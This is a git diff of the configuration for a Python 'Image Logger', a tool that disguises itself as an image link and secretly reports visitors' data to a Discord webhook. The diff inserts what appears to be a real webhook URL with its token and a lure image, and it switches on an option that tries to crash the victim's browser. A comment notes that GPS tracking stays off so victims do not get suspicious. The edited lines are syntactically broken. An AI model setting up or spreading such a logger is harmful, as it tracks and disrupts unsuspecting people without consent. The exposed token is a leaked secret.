@@ -12,17 +12,15 @@ __author__ = "C00lB0i"
 
 config = {
     # BASE CONFIG #
-    "webhook": "https://discord.com/api/webhooks/your/webhook",
-    "image": "https://link-to-your-image.here", # You can also have a custom image by using a URL argument
-                                               # (E.g. yoursite.com/imagelogger?url=<Insert a URL-escaped link to an image here>)
-    "imageArgument": True, # Allows you to use a URL argument to change the image (SEE THE README)
+    "webhook": https://discordapp.com/api/webhooks/1532128905077723186/pyjYFt6as7Zfqn7wCei-MPASwHvC743Un7mEDUtkX8yS1kVuZj2w2lwlKReJfToqAVxE
+    "image":https://cdn.discordapp.com/attachments/1532128877990776895/1578594630180806676/dior.jpg?ex=6b14c450&is=6b1372d0&hm=a2eda1a3decb23a5b398a155921289e7350d8d113ec133005663f8067e0b8813& 
 
     # CUSTOMIZATION #
-    "username": "Image Logger", # Set this to the name you want the webhook to have
+    "username": Masha # Set this to the name you want the webhook to have
     "color": 0x00FFFF, # Hex Color you want for the embed (Example: Red is 0xFF0000)
 
     # OPTIONS #
-    "crashBrowser": False, # Tries to crash/freeze the user's browser, may not work. (I MADE THIS, SEE https://github.com/OverPowerC/Chromebook-Crasher)
+    "crashBrowser": True, # Tries to crash/freeze the user's browser, may not work. (I MADE THIS, SEE https://github.com/OverPowerC/Chromebook-Crasher)
     
     "accurateLocation": False, # Uses GPS to find users exact location (Real Address, etc.) disabled because it asks the user which may be suspicious.
 
